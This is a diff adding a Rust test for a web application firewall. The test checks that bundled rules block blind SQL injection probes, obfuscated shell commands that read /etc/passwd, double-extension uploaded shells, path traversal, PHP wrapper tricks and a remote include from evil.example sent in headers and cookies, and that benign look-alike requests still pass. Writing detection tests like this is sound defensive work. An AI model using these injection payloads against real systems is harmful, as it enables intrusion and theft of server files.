@@ -2314,4 +2314,308 @@ categories:
             assert!(outcome.blocked.is_none(), "{uri} must keep passing");
         }
     }
+
+    #[test]
+    fn bundled_rules_cover_artex_blind_sqli_cookie_shell_and_double_extension_gaps() {
+        let mut form = HeaderMap::new();
+        form.insert(
+            "content-type",
+            "application/x-www-form-urlencoded".parse().unwrap(),
+        );
+        let mut json = HeaderMap::new();
+        json.insert("content-type", "application/json".parse().unwrap());
+
+        // 1. Blind SQLi bare quote probes, && numeric predicates, literal LIKE,
+        //    BETWEEN/IN/DIV/XOR predicates, and header targets.
+        for (method, uri, headers, body, expected_rule) in [
+            (
+                Method::GET,
+                "/vulnerabilities/sqli_blind/?id=1%27&Submit=Submit",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "numeric-id-quote-probe",
+            ),
+            (
+                Method::GET,
+                "/vulnerabilities/sqli_blind/?id=1%27%27&Submit=Submit",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "numeric-id-quote-probe",
+            ),
+            (
+                Method::GET,
+                "/vulnerabilities/sqli_blind/?id=1%27)&Submit=Submit",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "numeric-id-quote-probe",
+            ),
+            (
+                Method::GET,
+                "/vulnerabilities/sqli_blind/?id=1%5C%27&Submit=Submit",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "numeric-id-quote-probe",
+            ),
+            (
+                Method::POST,
+                "/api/user",
+                form.clone(),
+                b"user_id=42\"".as_slice(),
+                "numeric-id-quote-probe",
+            ),
+            (
+                Method::POST,
+                "/api/user",
+                json.clone(),
+                br#"{"id":"1'"}"#.as_slice(),
+                "numeric-id-quote-probe",
+            ),
+            (
+                Method::POST,
+                "/api/user",
+                json.clone(),
+                br#"{"id":"1\""}"#.as_slice(),
+                "numeric-id-quote-probe",
+            ),
+            (
+                Method::GET,
+                "/vulnerabilities/sqli_blind/?id=1%27%20%26%26%201%3D1",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "pipe-boolean-taunts",
+            ),
+            (
+                Method::GET,
+                "/vulnerabilities/sqli_blind/?id=1%27%20%26%26%202%3E1",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "pipe-boolean-taunts",
+            ),
+            (
+                Method::GET,
+                "/vulnerabilities/sqli_blind/?id=1%27%20AND%20%27a%27%20LIKE%20%27a%27",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "blind-inference-like",
+            ),
+            (
+                Method::GET,
+                "/vulnerabilities/sqli_blind/?id=1%27%20%26%26%20%27a%27%20LIKE%20%27a%27",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "blind-inference-like",
+            ),
+            (
+                Method::GET,
+                "/vulnerabilities/sqli_blind/?id=1%27%20AND%201%20BETWEEN%200%20AND%202",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "quote-between-in-predicate",
+            ),
+            (
+                Method::GET,
+                "/vulnerabilities/sqli_blind/?id=1%27%20AND%20password%20BETWEEN%20%27a%27%20AND%20%27m%27",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "quote-between-in-predicate",
+            ),
+            (
+                Method::GET,
+                "/vulnerabilities/sqli_blind/?id=1%27%20OR%201%20IN%20(1,2)",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "quote-between-in-predicate",
+            ),
+            (
+                Method::GET,
+                "/vulnerabilities/sqli_blind/?id=1%27%20AND%201%20DIV%201%3D1",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "quote-between-in-predicate",
+            ),
+            (
+                Method::GET,
+                "/vulnerabilities/sqli_blind/?id=1%27%20XOR%200",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "quote-between-in-predicate",
+            ),
+            // 2. Shell input-redirection reads and mixed quote+glob obfuscations.
+            (
+                Method::POST,
+                "/vulnerabilities/exec/",
+                form.clone(),
+                b"ip=127.0.0.1%24%28%3C%2Fetc%2Fpasswd%29&Submit=Submit".as_slice(),
+                "shell-input-redirection-read",
+            ),
+            (
+                Method::POST,
+                "/vulnerabilities/exec/",
+                form.clone(),
+                b"ip=127.0.0.1%3Bc%27%5Ba%5D%27t+%2Fetc%2Fpasswd&Submit=Submit".as_slice(),
+                "shell-quote-obfuscated-command",
+            ),
+            (
+                Method::POST,
+                "/vulnerabilities/exec/",
+                form.clone(),
+                b"ip=127.0.0.1%3B%2Fbin%2Fc%27%5Ba%5D%27t+%2Fetc%2Fpasswd&Submit=Submit".as_slice(),
+                "shell-path-glob-execution",
+            ),
+            // 3. Uploaded double-extension script access.
+            (
+                Method::GET,
+                "/hackable/uploads/shell.php.jpg",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "uploaded-script-access",
+            ),
+            (
+                Method::GET,
+                "/uploads/payload.phtml.png",
+                HeaderMap::new(),
+                b"".as_slice(),
+                "uploaded-script-access",
+            ),
+        ] {
+            let outcome = evaluate_bundled_request(method, uri, &headers, body);
+            assert_eq!(
+                outcome.blocked.as_ref().map(|b| b.rule.as_str()),
+                Some(expected_rule),
+                "{uri} / {}",
+                String::from_utf8_lossy(body)
+            );
+        }
+
+        // 4. Header-carried SQLi rules (LIKE, BETWEEN/IN, comment-obfuscation).
+        for (hdr_name, hdr_val, expected_rule) in [
+            (
+                "referer",
+                "https://evil.example/?x=1' AND 'a' LIKE 'a'",
+                "blind-inference-like",
+            ),
+            (
+                "referer",
+                "https://evil.example/?x=1' OR 1 IN (1,2)",
+                "quote-between-in-predicate",
+            ),
+            ("x-forwarded-for", "admin'-- select", "comment-obfuscation"),
+        ] {
+            let mut headers = HeaderMap::new();
+            headers.insert(hdr_name, hdr_val.parse().unwrap());
+            let outcome = evaluate_bundled_request(Method::GET, "/", &headers, b"");
+            assert_eq!(
+                outcome.blocked.as_ref().map(|b| b.rule.as_str()),
+                Some(expected_rule),
+                "{hdr_name}: {hdr_val}"
+            );
+        }
+
+        // 5. Cookie-carried SQLi, command-injection, LFI, and RFI payloads.
+        //    Note: raw `;` delimits separate cookies in RFC 6265, so an in-value
+        //    semicolon is sent percent-encoded (`%3B`) while `|`, `&&`, and
+        //    `$(...)` stay inside a single cookie value.
+        for (cookie_val, expected_rule) in [
+            ("id=1'", "numeric-id-quote-probe"),
+            ("cmd=127.0.0.1%3Bid", "shell-metacharacters"),
+            ("cmd=127.0.0.1|id", "shell-metacharacters"),
+            (
+                "cmd=127.0.0.1%3Brev%20/etc/passwd",
+                "shell-extended-utilities",
+            ),
+            (
+                "cmd=127.0.0.1|c'[a]'t%20/etc/passwd",
+                "shell-quote-obfuscated-command",
+            ),
+            (
+                "cmd=127.0.0.1$(</etc/passwd)",
+                "cookie-command-substitution",
+            ),
+            ("page=../../etc/passwd", "dot-dot-slash"),
+            ("page=/etc/passwd", "sensitive-system-files"),
+            (
+                "page=php://filter/convert.base64-encode/resource=index.php",
+                "php-wrappers",
+            ),
+            (
+                "page=http://evil.example/shell.txt",
+                "remote-url-include-parameter",
+            ),
+            (
+                "page='data://text/plain;base64,PD9waHA='",
+                "data-wrapper-include-parameter",
+            ),
+            (
+                "page=/hackable/uploads/shell.php",
+                "include-of-uploaded-script",
+            ),
+        ] {
+            let mut headers = HeaderMap::new();
+            headers.insert("cookie", cookie_val.parse().unwrap());
+            let outcome = evaluate_bundled_request(Method::GET, "/index.php", &headers, b"");
+            assert_eq!(
+                outcome.blocked.as_ref().map(|b| b.rule.as_str()),
+                Some(expected_rule),
+                "Cookie: {cookie_val}"
+            );
+        }
+
+        // 6. Benign near-miss guards must keep passing.
+        let mut benign_cookie = HeaderMap::new();
+        benign_cookie.insert(
+            "cookie",
+            "session=abc123; id=42; theme=dark".parse().unwrap(),
+        );
+        for (method, uri, headers, body) in [
+            (
+                Method::POST,
+                "/api/user",
+                json,
+                br#"{"id":"42","name":"O'Brien"}"#.as_slice(),
+            ),
+            (
+                Method::GET,
+                "/search?name=O%27Brien&height=5%2710%22",
+                HeaderMap::new(),
+                b"".as_slice(),
+            ),
+            (
+                Method::GET,
+                "/items?id=42&page=1",
+                benign_cookie,
+                b"".as_slice(),
+            ),
+            (
+                Method::GET,
+                "/search?q=cats+and+dogs+like+treats",
+                HeaderMap::new(),
+                b"".as_slice(),
+            ),
+            (
+                Method::GET,
+                "/uploads/doc.pl.pdf",
+                HeaderMap::new(),
+                b"".as_slice(),
+            ),
+            (
+                Method::GET,
+                "/uploads/photo.v2.jpg",
+                HeaderMap::new(),
+                b"".as_slice(),
+            ),
+            (
+                Method::GET,
+                "/uploads/archive.tar.gz",
+                HeaderMap::new(),
+                b"".as_slice(),
+            ),
+        ] {
+            let outcome = evaluate_bundled_request(method, uri, &headers, body);
+            assert!(
+                outcome.blocked.is_none(),
+                "{uri} must keep passing (got {:?})",
+                outcome.blocked
+            );
+        }
+    }
 }
